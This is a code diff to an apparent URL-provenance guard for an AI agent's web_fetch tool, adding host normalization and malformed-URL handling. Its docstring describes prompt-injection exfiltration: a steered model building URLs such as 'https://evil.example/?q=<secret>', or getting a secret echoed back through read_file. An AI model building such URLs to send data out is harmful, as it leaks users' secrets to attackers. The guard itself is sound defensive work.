@@ -4,8 +4,11 @@
 ``web_fetch`` runs without asking only on URLs that appeared in the
 conversation, as Anthropic's server-side ``web_fetch`` does: a model steered
 by injected text cannot then send data out by building a URL of its own
-(``https://evil.example/?q=<secret>``). URLs the user typed are fetched
-as given; URLs from tool results (search results, pages, files) also obey
+(``https://evil.example/?q=<secret>``). Only text the model cannot shape
+counts: user messages, and what ``web_search`` and ``web_fetch`` returned.
+Other tool results do not, because they echo the model's own arguments
+(``read_file("https://x/?q=<secret>")`` → "… is not a file"). URLs the user
+typed are fetched as given; URLs from search results and pages also obey
 robots.txt, as in the MCP reference fetch server.
 """
 
@@ -21,12 +24,30 @@ TRAILING = ".,;:!?*'\""
 PAIRS = {")": "(", "]": "[", "}": "{"}
 
 
-def normalize(url: str) -> str:
-    """Comparable form: lower-case scheme and host, no fragment, ``/`` for an empty path."""
-    parts = urlsplit(url.strip())
-    return urlunsplit(
-        (parts.scheme.lower(), parts.netloc.lower(), parts.path or "/", parts.query, "")
-    )
+def host_key(host: str) -> str:
+    """A host name as rules compare it: lower case, no trailing dot, IDNA (``xn--``)."""
+    host = host.strip().lower().rstrip(".")
+    try:
+        return host.encode("idna").decode("ascii")
+    except UnicodeError:
+        return host
+
+
+def normalize(url: str) -> str | None:
+    """Comparable form (scheme, host key, port, path or ``/``, query; no fragment).
+
+    None for text that only looks like a URL (``http://[::1``)."""
+    try:
+        parts = urlsplit(url.strip())
+        host, port = parts.hostname, parts.port
+    except ValueError:
+        return None
+    if not host:
+        return None
+    netloc = host_key(host) + (f":{port}" if port else "")
+    if ":" in host:  # IPv6 literal
+        netloc = f"[{host}]" + (f":{port}" if port else "")
+    return urlunsplit((parts.scheme.lower(), netloc, parts.path or "/", parts.query, ""))
 
 
 def find(text: str) -> list[str]:
@@ -53,8 +74,9 @@ class UrlLedger:
     def note(self, text: str, source: Source) -> None:
         for url in find(text):
             key = normalize(url)
-            if self._seen.get(key) != "user":  # what the user typed stays "user"
+            if key is not None and self._seen.get(key) != "user":  # "user" stays
                 self._seen[key] = source
 
     def source(self, url: str) -> Source | None:
-        return self._seen.get(normalize(url))
+        key = normalize(url)
+        return None if key is None else self._seen.get(key)
